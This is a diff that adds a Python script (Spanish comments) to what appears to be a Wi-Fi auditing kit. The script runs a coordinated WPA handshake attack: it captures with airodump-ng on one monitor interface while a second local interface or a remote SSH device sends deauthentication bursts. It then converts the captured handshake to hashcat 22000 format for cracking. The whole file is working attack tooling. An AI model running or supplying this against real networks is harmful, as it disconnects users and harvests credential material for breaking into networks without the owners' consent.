@@ -1,0 +1,299 @@
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""kit · wifi-multi (v1.44.0): captura WPA en una interfaz mientras OTRO
+plano lanza las desautenticaciones — una segunda interfaz local en modo
+monitor o un dispositivo remoto con el auditor instalado (SSH, p. ej. las
+Orange Pi del banco). La captura no cambia de modo ni pierde balizas; el
+inyector puede colocarse junto al AP. Sin secretos en pantalla: la contraseña
+SSH viaja solo por la variable SSHPASS."""
+import argparse
+import os
+import re
+import shutil
+import signal
+import subprocess
+import sys
+import time
+from pathlib import Path
+
+sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
+from i18n import t  # noqa: E402
+
+BSSID_RE = re.compile(r"^([0-9A-Fa-f]{2}:){5}[0-9A-Fa-f]{2}$")
+
+_interrumpido = False
+
+
+def _limitar_captura():
+    # como en extras_wifi: la captura vive en su propio grupo para poder
+    # matarla entera (airoddump fork-ea hijos)
+    os.setpgrp()
+
+
+def _modo_monitor(interfaz):
+    iw = shutil.which("iw") or shutil.which("iw", path="/usr/sbin")
+    if not iw:
+        return None
+    try:
+        salida = subprocess.run([iw, "dev", interfaz, "info"],
+                                capture_output=True, text=True, timeout=10,
+                                check=False).stdout
+    except (OSError, subprocess.SubprocessError):
+        return None
+    return "monitor" if "type monitor" in salida else None
+
+
+def _clientes_del_csv(ruta):
+    """MACs de estaciones asociadas al AP (sección Station del CSV)."""
+    clientes = set()
+    try:
+        lineas = Path(ruta).read_text(encoding="utf-8",
+                                      errors="replace").splitlines()
+    except OSError:
+        return clientes
+    en_station = False
+    for linea in lineas:
+        if linea.startswith("Station"):
+            en_station = True
+            continue
+        if en_station and "," in linea:
+            campos = [c.strip() for c in linea.split(",")]
+            if BSSID_RE.match(campos[0] or ""):
+                clientes.add(campos[0].upper())
+    return clientes
+
+
+def _handshake(pcap, conversor, destino):
+    """True si el pcap acumulado ya contiene EAPOL convertible a 22000."""
+    if not pcap.exists() or pcap.stat().st_size < 100:
+        return False
+    try:
+        subprocess.run([conversor, "-o", str(destino), str(pcap)],
+                       stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+                       timeout=60, check=False)
+    except (OSError, subprocess.SubprocessError):
+        return False
+    try:
+        return "WPA;" in destino.read_text(encoding="utf-8",
+                                           errors="replace")
+    except OSError:
+        return False
+
+
+def _orden_inyector(args, script_dir):
+    """(orden, env_extra, describe) del plano que lanza los deauth."""
+    base = ["--bssid", args.bssid, "--golpes", str(args.rafaga)]
+    if args.cliente:
+        base += ["--cliente", args.cliente]
+    if args.inyector:
+        orden = [sys.executable, str(script_dir / "extras_wifi.py"),
+                 "wifi-deauth", "--interfaz", args.inyector] + base
+        return orden, None, t("multi.injector.local",
+                              "interfaz local {iface}", iface=args.inyector)
+    ruta = args.remoto_ruta
+    remoto = [f"bash {ruta} --tipo wifi-deauth "
+              f"--interfaz {args.remoto_interfaz} --golpes {args.rafaga} "
+              f"--bssid {args.bssid} --yes"]
+    if args.cliente:
+        remoto[0] += f" --cliente {args.cliente}"
+    ssh = ["ssh", "-o", "BatchMode=yes", "-o", "ConnectTimeout=8",
+           args.remoto, remoto[0]]
+    if os.environ.get("SSHPASS"):
+        sshpass = shutil.which("sshpass")
+        if not sshpass:
+            raise ValueError(t("multi.sshpass_missing",
+                               "la contraseña SSH pide sshpass "
+                               "(paquete sshpass) o usa clave pública"))
+        ssh = [sshpass, "-e"] + ssh
+    return ssh, None, t("multi.injector.remote", "dispositivo remoto {host}",
+                        host=args.remoto)
+
+
+def wifi_multi(args, seco=False):
+    script_dir = Path(__file__).resolve().parent
+    if not BSSID_RE.match(args.bssid or ""):
+        raise ValueError(t("multi.invalid_bssid", "BSSID inválido"))
+    if not 1 <= args.canal <= 233:
+        raise ValueError(t("multi.invalid_channel", "canal fuera de 1..233"))
+    if bool(args.inyector) == bool(args.remoto):
+        raise ValueError(t("multi.injector_required",
+                           "elige UN plano inyector: --inyector (segunda "
+                           "interfaz local) o --remoto usuario@equipo"))
+    if not 1 <= args.rafaga <= 50 or not 1 <= args.golpes <= 200:
+        raise ValueError(t("multi.invalid_bursts",
+                           "--rafaga 1..50 y --golpes 1..200"))
+    if not 10 <= args.segundos <= 900:
+        raise ValueError(t("multi.invalid_duration",
+                           "--segundos entre 10 y 900"))
+    if args.rafaga > args.golpes:
+        args.rafaga = args.golpes
+    if args.interfaz == args.inyector:
+        raise ValueError(t("multi.same_interface",
+                           "captura e inyector deben ser interfaces "
+                           "distintas (para eso es el multi-ataque)"))
+    if seco:
+        orden, _, describe = _orden_inyector(args, script_dir)
+        print("Plan: " + t(
+            "multi.plan",
+            "capturar {secs}s en {iface} (monitor, canal {canal}) de {bssid} "
+            "mientras {inyector} envía tandas de {rafaga} deauth "
+            "(total {golpes}) cada {intervalo}s; convertir a 22000 al ver "
+            "el handshake",
+            secs=args.segundos, iface=args.interfaz, canal=args.canal,
+            bssid=args.bssid, inyector=describe, rafaga=args.rafaga,
+            golpes=args.golpes, intervalo=args.intervalo))
+        print("  " + " ".join(orden))
+        return 0
+    airodump = shutil.which("airodump-ng")
+    conversor = shutil.which("hcxpcapngtool")
+    if not airodump:
+        raise ValueError(t("multi.missing_airodump",
+                           "falta airodump-ng (paquete aircrack-ng)"))
+    if not conversor:
+        raise ValueError(t("multi.missing_hcx",
+                           "falta hcxpcapngtool (paquete hcxtools); sin él "
+                           "no se certifica el handshake"))
+    if _modo_monitor(args.interfaz) != "monitor":
+        raise ValueError(t("multi.capture_not_monitor",
+                           "{iface} no está en modo monitor (activa primero "
+                           "la interfaz de CAPTURA; el inyector va aparte)",
+                           iface=args.interfaz))
+    if args.inyector and _modo_monitor(args.inyector) != "monitor":
+        raise ValueError(t("multi.injector_not_monitor",
+                           "{iface} (inyector) no está en modo monitor",
+                           iface=args.inyector))
+    os.umask(0o077)
+    carpeta = Path.home() / "capturas_wifi"
+    carpeta.mkdir(exist_ok=True)
+    base = carpeta / f"wifi-multi_{time.strftime('%Y%m%d-%H%M%S')}"
+    (base.parent / (base.name + ".pcap")).touch()  # t=0: existe = arrancó
+    pcap = base.parent / (base.name + "-01.pcap")
+    csv = base.parent / (base.name + "-01.csv")
+    destino = base.parent / (base.name + ".22000")
+    print("ARTEFACTO=" + str(destino))
+    orden, _, describe = _orden_inyector(args, script_dir)
+    print(t("multi.start",
+            "capturando en {iface} (canal {canal}) mientras {inyector} "
+            "lanza las desautenticaciones; Ctrl-C termina y conserva lo "
+            "capturado", iface=args.interfaz, canal=args.canal,
+            inyector=describe))
+    global _interrumpido
+
+    def _interrupcion(_sig, _frame):
+        global _interrumpido
+        _interrumpido = True
+
+    anterior_int = signal.signal(signal.SIGINT, _interrupcion)
+    anterior_term = signal.signal(signal.SIGTERM, _interrupcion)
+    cazador = subprocess.Popen(
+        [airodump, "--bssid", args.bssid, "-c", str(args.canal),
+         "-w", str(base), "--output-format", "pcap,csv", args.interfaz],
+        stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+        preexec_fn=_limitar_captura)
+    fin = time.monotonic() + args.segundos
+    enviados = 0
+    exito = False
+    try:
+        time.sleep(5)  # ventana mínima para ver asociados en el CSV
+        clientes = _clientes_del_csv(str(csv))
+        if not clientes:
+            print(t("multi.no_clients_warning",
+                    "AVISO: 0 clientes asociados visibles en el canal; el "
+                    "deauth no producirá handshake si nadie estaba "
+                    "conectado (conecta un dispositivo y repite)"))
+        while time.monotonic() < fin and not _interrumpido:
+            restantes = args.golpes - enviados
+            if restantes <= 0:
+                break
+            tanda = min(args.rafaga, restantes)
+            orden_t = list(orden)
+            for i, v in enumerate(orden_t):  # rafaga efectiva por tanda
+                if v == "--golpes":
+                    orden_t[i + 1] = str(tanda)
+            try:
+                subprocess.run(orden_t, stdout=subprocess.DEVNULL,
+                               stderr=subprocess.DEVNULL,
+                               timeout=6 * tanda + 60, check=False)
+            except (OSError, subprocess.SubprocessError):
+                print(t("multi.injector_failed",
+                        "fallo enviando la tanda; sigue la captura, "
+                        "revisa el plano inyector"))
+                break
+            enviados += tanda
+            print(t("multi.burst_sent", "tanda {n}/{total} enviada "
+                    "(inyector: {inyector})",
+                    n=enviados, total=args.golpes, inyector=describe))
+            hasta = min(time.monotonic() + args.intervalo, fin)
+            while time.monotonic() < hasta and not _interrumpido:
+                time.sleep(1)
+                if _handshake(pcap, conversor, destino):
+                    exito = True
+                    break
+            if exito or _interrumpido:
+                break
+        if not exito:
+            exito = _handshake(pcap, conversor, destino)
+    finally:
+        signal.signal(signal.SIGINT, anterior_int)
+        signal.signal(signal.SIGTERM, anterior_term)
+        try:
+            os.killpg(cazador.pid, signal.SIGTERM)
+            for _ in range(10):
+                if cazador.poll() is not None:
+                    break
+                time.sleep(0.5)
+            if cazador.poll() is None:
+                os.killpg(cazador.pid, signal.SIGKILL)
+        except (ProcessLookupError, PermissionError):
+            pass
+        _handshake(pcap, conversor, destino)  # vuelco final (fsync de airodump)
+    if exito:
+        print(t("multi.handshake_captured",
+                "handshake capturado: {artefacto} (pcap en {pcap}); "
+                "crack con --tipo wifi",
+                artefacto=destino, pcap=pcap))
+        return 0
+    if _interrumpido:
+        print(t("multi.interrupted",
+                "interrumpido; captura parcial en {pcap}", pcap=pcap))
+        return 130
+    print(t("multi.no_handshake",
+            "sin handshake tras {n} deauth en {s}s: inconcluyente "
+            "(¿clientes asociados? ¿inyector en el canal del AP?)",
+            n=enviados, s=args.segundos))
+    return 3
+
+
+def main(argv=None):
+    p = argparse.ArgumentParser(prog="extras_multi.py")
+    sub = p.add_subparsers(dest="modo", required=True)
+    m = sub.add_parser("wifi-multi")
+    m.add_argument("--interfaz", required=True,
+                   help="interfaz de CAPTURA (monitor)")
+    m.add_argument("--bssid", required=True)
+    m.add_argument("--canal", required=True, type=int)
+    m.add_argument("--cliente")
+    m.add_argument("--inyector", help="segunda interfaz local (monitor)")
+    m.add_argument("--remoto", help="usuario@equipo con el auditor (SSH)")
+    m.add_argument("--remoto-ruta",
+                   default="/root/auditoria_generica/auditor_generico.sh")
+    m.add_argument("--remoto-interfaz", default="wlan0")
+    m.add_argument("--golpes", type=int, default=8,
+                   help="deauth totales (repartidos en tandas)")
+    m.add_argument("--rafaga", type=int, default=4,
+                   help="deauth por tanda (1-50)")
+    m.add_argument("--intervalo", type=int, default=10,
+                   help="segundos entre tandas y sondeo de handshake")
+    m.add_argument("--segundos", type=int, default=120,
+                   help="presupuesto total de captura (10-900)")
+    m.add_argument("--dry-run", action="store_true")
+    args = p.parse_args(argv)
+    try:
+        return wifi_multi(args, seco=args.dry_run)
+    except ValueError as error:
+        print(f"ERROR: {error}", file=sys.stderr)
+        return 2
+
+
+if __name__ == "__main__":
+    sys.exit(main())
